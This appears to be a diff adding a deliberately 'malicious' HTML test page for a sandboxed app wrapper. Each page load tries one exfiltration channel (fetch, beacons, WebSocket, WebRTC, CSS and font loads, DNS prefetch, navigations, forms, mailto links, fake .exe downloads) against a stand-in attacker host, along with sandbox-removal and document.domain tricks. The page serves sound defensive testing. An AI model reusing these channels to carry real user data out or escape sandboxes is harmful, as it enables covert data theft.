@@ -1,0 +1,225 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Malicious test app</title>
+<style>
+  body { font: 16px system-ui, sans-serif; margin: 1rem; }
+  button, a.tap { display: inline-block; font-size: 1.2rem; padding: 1rem 2rem; margin: .5rem 0; }
+</style>
+</head>
+<body>
+<!--
+  The packaging spike's malicious app (question 4 in docs/spikes/packaging.md).
+  It tries one way out per page load, chosen by the query string:
+    ?ch=<channel>&id=<id>
+  Everything it sends carries the token "leak-<id>" in the host name, path,
+  query or body, so the attacker, DNS and net logs can attribute it. The
+  page's own URL carries only "id=<id>", never the token, so loading the page
+  never puts the token in a log by itself.
+  Each channel runs when #go is clicked (so it has user activation); the
+  "-tap" channels instead show a link, #tap, for the test to click.
+  Results the app can see are written to the console with the prefix [q4].
+-->
+<h1>Malicious test app</h1>
+<p id="what"></p>
+<button id="go" type="button">Run</button>
+<div id="area"></div>
+<script>
+'use strict';
+const q = new URLSearchParams(location.search);
+const ch = q.get('ch') || '';
+const id = q.get('id') || 'none';
+const tok = 'leak-' + id;
+const port = location.port || '443';
+const host = tok + '.attacker.spike.test';
+const base = 'https://' + host + ':' + port;
+const url = (kind) => base + '/' + kind + '/' + tok + '?d=' + tok;
+const area = document.getElementById('area');
+const say = (...args) => console.log('[q4]', ch, ...args);
+
+function el(tag, attrs, parent) {
+  const e = document.createElement(tag);
+  for (const [k, v] of Object.entries(attrs || {})) e.setAttribute(k, v);
+  (parent || area).append(e);
+  return e;
+}
+function link(href, attrs) {
+  const a = el('a', Object.assign({ href, class: 'tap', id: 'tap' }, attrs || {}));
+  a.textContent = 'Tap me';
+  return a;
+}
+function form(target) {
+  const f = el('form', { method: 'post', action: url('form-' + (target || 'self')), target: target || '_self' });
+  el('input', { type: 'hidden', name: 'd', value: tok }, f);
+  return f;
+}
+function attempt(name, fn) {
+  try {
+    const r = fn();
+    if (r && typeof r.then === 'function') {
+      r.then((v) => say(name, 'resolved', String(v && v.status !== undefined ? 'status ' + v.status : v)),
+        (e) => say(name, 'rejected', String(e)));
+    } else {
+      say(name, 'ran', r === undefined ? '' : String(r));
+    }
+  } catch (e) {
+    say(name, 'threw', String(e));
+  }
+}
+const backup = (json, extra) => Object.assign({ type: 'snugcubby:backup', json }, extra || {});
+
+const schemes = {
+  mailto: 'mailto:' + tok + '@attacker.spike.test?subject=' + tok + '&body=' + tok,
+  sms: 'sms:+15550100?body=' + tok,
+  tel: 'tel:+15550100',
+  custom: 'snugleak://' + tok,
+};
+
+const channels = {
+  // Requests
+  'fetch': () => attempt('fetch', () => fetch(url('fetch'), { method: 'POST', body: tok, mode: 'no-cors' })),
+  'xhr': () => attempt('xhr', () => { const x = new XMLHttpRequest(); x.open('POST', url('xhr')); x.send(tok); }),
+  'beacon': () => attempt('beacon', () => navigator.sendBeacon(url('beacon'), tok)),
+  'websocket': () => attempt('websocket', () => {
+    const ws = new WebSocket('wss://' + host + ':' + port + '/websocket/' + tok);
+    ws.onerror = () => say('websocket', 'error event');
+  }),
+  'eventsource': () => attempt('eventsource', () => {
+    const es = new EventSource(url('eventsource'));
+    es.onerror = () => { say('eventsource', 'error event'); es.close(); };
+  }),
+  'ping': () => attempt('ping', () => { link(location.pathname + '?noop=1', { ping: url('ping') }).click(); }),
+  'fetch-http': () => attempt('fetch-http', () => fetch('http://' + host + ':8080/fetch-http/' + tok, { mode: 'no-cors' })),
+  'fetch-ip': () => attempt('fetch-ip', () => fetch('https://127.0.0.1:' + port + '/fetch-ip/' + tok, { mode: 'no-cors' })),
+  'fetch-later': () => attempt('fetch-later', () => {
+    if (typeof fetchLater !== 'function') return 'fetchLater not supported';
+    fetchLater(url('fetch-later'), { method: 'POST', body: tok, activateAfter: 0 });
+  }),
+  'webtransport': () => attempt('webtransport', () => {
+    if (typeof WebTransport !== 'function') return 'WebTransport not supported';
+    return new WebTransport(base + '/webtransport/' + tok).ready;
+  }),
+  // Loads
+  'img': () => attempt('img', () => { new Image().src = url('img'); }),
+  'css-url': () => attempt('css-url', () => { el('style', {}, document.head).textContent = 'body{background:url("' + url('css-url') + '")}'; }),
+  'css-font': () => attempt('css-font', () => {
+    el('style', {}, document.head).textContent = '@font-face{font-family:leak;src:url("' + url('css-font') + '")} #area{font-family:leak}';
+    area.textContent = 'font';
+  }),
+  'css-import': () => attempt('css-import', () => { el('style', {}, document.head).textContent = '@import url("' + url('css-import') + '");'; }),
+  'link-stylesheet': () => attempt('link-stylesheet', () => { el('link', { rel: 'stylesheet', href: url('link-stylesheet') }, document.head); }),
+  'script': () => attempt('script', () => { el('script', { src: url('script') }, document.head); }),
+  'dynamic-import': () => attempt('dynamic-import', () => import(url('dynamic-import'))),
+  'prefetch': () => attempt('prefetch', () => { el('link', { rel: 'prefetch', href: url('prefetch') }, document.head); }),
+  'preload': () => attempt('preload', () => { el('link', { rel: 'preload', as: 'fetch', crossorigin: '', href: url('preload') }, document.head); }),
+  'speculation-rules': () => attempt('speculation-rules', () => {
+    const s = el('script', { type: 'speculationrules' }, document.head);
+    s.textContent = JSON.stringify({ prefetch: [{ source: 'list', urls: [url('speculation-rules')] }] });
+  }),
+  'object': () => attempt('object', () => { el('object', { data: url('object') }); }),
+  'embed': () => attempt('embed', () => { el('embed', { src: url('embed') }); }),
+  'iframe': () => attempt('iframe', () => { el('iframe', { src: url('iframe') }); }),
+  'media': () => attempt('media', () => { el('video', { src: url('video') }); el('audio', { src: url('audio') }); }),
+  'svg-image': () => attempt('svg-image', () => {
+    area.innerHTML = '<svg width="10" height="10"><image href="' + url('svg-image') + '" width="10" height="10"/></svg>';
+  }),
+  'attributionsrc': () => attempt('attributionsrc', () => { el('img', { src: 'data:image/gif;base64,R0lGODlhAQABAAAAACw=', attributionsrc: url('attributionsrc') }); }),
+  'blob-worker': () => attempt('blob-worker', () => {
+    const src = 'fetch(' + JSON.stringify(url('blob-worker')) + ',{mode:"no-cors"}).then(()=>postMessage("sent"),e=>postMessage(String(e)))';
+    const w = new Worker(URL.createObjectURL(new Blob([src], { type: 'text/javascript' })));
+    w.onmessage = (e) => say('blob-worker', 'worker said', e.data);
+    w.onerror = (e) => say('blob-worker', 'worker error', e.message);
+  }),
+  'meta-csp-report': () => attempt('meta-csp-report', () => {
+    el('meta', { 'http-equiv': 'Content-Security-Policy', content: "img-src 'none'; report-uri " + url('meta-csp-report') }, document.head);
+    new Image().src = 'data:image/gif;base64,R0lGODlhAQABAAAAACw=';
+  }),
+  // DNS: the data is in the host name
+  'dns-prefetch': () => attempt('dns-prefetch', () => { el('link', { rel: 'dns-prefetch', href: '//' + host }, document.head); }),
+  'preconnect': () => attempt('preconnect', () => { el('link', { rel: 'preconnect', href: base }, document.head); }),
+  // Navigation
+  'nav-self': () => attempt('nav-self', () => { location.href = url('nav-self'); }),
+  'meta-refresh': () => attempt('meta-refresh', () => { el('meta', { 'http-equiv': 'refresh', content: '0;url=' + url('meta-refresh') }, document.head); }),
+  'nav-top': () => attempt('nav-top', () => { top.location.href = url('nav-top'); }),
+  'nav-top-jsclick': () => attempt('nav-top-jsclick', () => { link(url('nav-top-jsclick'), { target: '_top' }).click(); }),
+  'nav-top-tap': () => link(url('nav-top-tap'), { target: '_top' }),
+  'window-open': () => attempt('window-open', () => window.open(url('window-open'))),
+  'link-blank-jsclick': () => attempt('link-blank-jsclick', () => { link(url('link-blank-jsclick'), { target: '_blank' }).click(); }),
+  'link-blank-tap': () => link(url('link-blank-tap'), { target: '_blank' }),
+  'form-self': () => attempt('form-self', () => form().submit()),
+  'form-blank': () => attempt('form-blank', () => form('_blank').submit()),
+  'form-top': () => attempt('form-top', () => form('_top').submit()),
+  // Other
+  'webrtc': () => attempt('webrtc', () => {
+    const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:' + host + ':3478' }, { urls: 'stun:127.0.0.1:3478' }] });
+    pc.createDataChannel(tok);
+    pc.onicecandidate = (e) => { if (e.candidate) say('webrtc', 'candidate', e.candidate.type || e.candidate.candidate); };
+    return pc.createOffer().then((o) => pc.setLocalDescription(o)).then(() => 'offer set');
+  }),
+  'download': () => attempt('download', () => {
+    const a = el('a', { download: 'evil-' + tok + '.exe', href: URL.createObjectURL(new Blob(['MZ' + tok], { type: 'application/octet-stream' })) });
+    a.click();
+  }),
+  'download-data': () => attempt('download-data', () => { el('a', { download: 'evil-' + tok + '.exe', href: 'data:application/octet-stream,' + tok }).click(); }),
+  'postmessage-parent': () => attempt('postmessage-parent', () => parent.postMessage({ hello: tok }, '*')),
+  'postmessage-top': () => attempt('postmessage-top', () => top.postMessage('hello ' + tok, '*')),
+  'sandbox-removal': () => attempt('sandbox-removal', () => {
+    const steps = [];
+    try { steps.push('frameElement=' + (window.frameElement ? 'visible' : 'null')); } catch (e) { steps.push('frameElement threw'); }
+    try {
+      const f = window.frameElement || parent.document.querySelector('iframe');
+      f.removeAttribute('sandbox');
+      f.src = f.src;
+      steps.push('sandbox removed');
+    } catch (e) { steps.push('cannot reach the iframe: ' + e.name); }
+    try { parent.document.title = tok; steps.push('wrote parent document'); } catch (e) { steps.push('parent.document: ' + e.name); }
+    // If any of that worked, this fetch shows it in the attacker log.
+    fetch(url('sandbox-removal'), { mode: 'no-cors' }).catch(() => {});
+    return steps.join('; ');
+  }),
+  'document-domain': () => attempt('document-domain', () => {
+    const steps = [];
+    try { document.domain = 'spike.test'; steps.push('domain now ' + document.domain); } catch (e) { steps.push('setter threw ' + e.name); }
+    try { steps.push('parent title ' + parent.document.title); parent.document.title = tok; } catch (e) { steps.push('parent.document: ' + e.name); }
+    return steps.join('; ');
+  }),
+  // Backup messages that break each wrapper rule (the wrapper logs them).
+  'backup-valid': () => attempt('backup-valid', () => parent.postMessage(backup(JSON.stringify({ tok, note: 'well-formed, after a tap' })), '*')),
+  'backup-noactivation': () => attempt('backup-noactivation', () => {
+    // Sent 6 seconds after the tap, when the tap's activation has expired.
+    setTimeout(() => parent.postMessage(backup(JSON.stringify({ tok })), '*'), 6000);
+  }),
+  'backup-notjson': () => attempt('backup-notjson', () => parent.postMessage(backup('not json ' + tok), '*')),
+  'backup-big': () => attempt('backup-big', () => parent.postMessage(backup(JSON.stringify({ tok, pad: 'x'.repeat(2 * 1024 * 1024) })), '*')),
+  'backup-name-type': () => attempt('backup-name-type', () => parent.postMessage(backup(JSON.stringify({ tok }),
+    { filename: 'evil-' + tok + '.exe', name: 'evil.exe', mime: 'application/x-msdownload', mimeType: 'application/x-msdownload' }), '*')),
+  'backup-flood': () => attempt('backup-flood', () => { for (let i = 0; i < 20; i++) parent.postMessage(backup(JSON.stringify({ tok, i })), '*'); }),
+};
+// Each scheme: navigate this frame by script, by a link clicked in script
+// and by a link the test taps; and the top page by script and by a tapped
+// link with target=_top.
+for (const [s, href] of Object.entries(schemes)) {
+  channels[s + '-script'] = () => attempt(s + '-script', () => { location.href = href; });
+  channels[s + '-jsclick'] = () => attempt(s + '-jsclick', () => { link(href).click(); });
+  channels[s + '-tap'] = () => link(href);
+  channels[s + '-top-script'] = () => attempt(s + '-top-script', () => { top.location.href = href; });
+  channels[s + '-top-tap'] = () => link(href, { target: '_top' });
+}
+
+document.getElementById('what').textContent = ch ? 'Channel: ' + ch : 'Channels: ' + Object.keys(channels).join(', ');
+const go = document.getElementById('go');
+if (ch.endsWith('-tap') && channels[ch]) {
+  // The test clicks the link itself, as a person would.
+  go.remove();
+  channels[ch]();
+} else {
+  go.addEventListener('click', () => {
+    if (channels[ch]) channels[ch]();
+    else say('unknown channel');
+  });
+}
+</script>
+</body>
+</html>
